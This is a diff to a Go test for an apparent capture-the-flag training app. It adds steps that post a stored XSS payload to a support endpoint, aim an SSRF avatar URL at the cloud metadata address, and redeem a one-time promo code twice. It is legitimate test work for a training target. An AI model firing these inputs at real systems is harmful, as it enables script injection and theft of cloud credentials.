@@ -154,6 +154,14 @@ func TestCTFFlow(t *testing.T) {
 		t.Fatalf("flag submit failed: %d %v", status, m)
 	}
 
+	// 8b. stored XSS — post a payload to support.
+	do(t, "POST", base+"/api/support", token, map[string]string{"body": "<img src=x onerror=alert(1)>"})
+	// 8c. SSRF — point the avatar at an internal address.
+	do(t, "POST", base+"/api/profile", token, map[string]any{"display_name": "me", "avatar": "http://169.254.169.254/latest/"})
+	// 8d. promo reuse — redeem the one-time code twice.
+	do(t, "POST", base+"/api/promo", token, map[string]string{"code": "WELCOME50"})
+	do(t, "POST", base+"/api/promo", token, map[string]string{"code": "WELCOME50"})
+
 	// 9. the scoreboard should now show every challenge solved.
 	_, m = do(t, "GET", base+"/api/game/challenges", "", nil)
 	prog := m["progress"].(map[string]any)
